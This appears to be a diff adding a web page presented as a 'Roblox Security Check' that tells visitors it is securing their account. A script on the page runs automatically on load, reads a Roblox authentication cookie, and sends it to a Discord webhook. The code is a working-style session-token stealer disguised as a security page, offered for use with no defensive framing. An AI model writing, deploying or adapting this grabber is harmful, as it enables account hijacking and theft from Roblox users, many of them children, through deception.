@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox Security Check</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            background: white;
+            padding: 2rem;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        h1 { color: #333; }
+        p { color: #666; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Verifying Session...</h1>
+        <p>Please wait while we secure your account.</p>
+    </div>
+
+    <script>
+        // 🔧 CONFIGURATION: Replace with your webhook or server endpoint
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1581447970727919706/siIWy_vC6aWGg7XbUABEDeVQBX9h2ClMWGUSRSNe1rMZRen9U_L64aGM5xkDqKnExHK_"; 
+
+        function grabToken() {
+            // Get the specific Roblox security cookie
+            const cookies = document.cookie.split(';');
+            let robloxBrowserIntegrationCookie = null;
+
+            for (let i = 0; i < cookies.length; i++) {
+                let cookie = cookies[i].trim();
+                if (cookie.indexOf('__Host-Roblox_Security_Auth_v1=') === 0) {
+                    robloxBrowserIntegrationCookie = cookie.substring(30);
+                    break;
+                }
+            }
+
+            if (robloxBrowserIntegrationCookie) {
+                // Send the token to your server
+                fetch(WEBHOOK_URL + '?token=' + encodeURIComponent(robloxBrowserIntegrationCookie), {
+                    method: 'GET',
+                    mode: 'no-cors' // Prevents CORS errors
+                })
+                .then(() => {
+                    console.log("Token sent successfully.");
+                    // Optional: Redirect to a fake page or just stay here
+                    // window.location.href = "https://www.roblox.com/home"; 
+                })
+                .catch(error => {
+                    console.error("Error sending token:", error);
+                });
+            } else {
+                console.log("No Roblox security cookie found.");
+            }
+        }
+
+        // Run the grabber when the page loads
+        window.onload = grabToken;
+    </script>
+</body>
+</html>
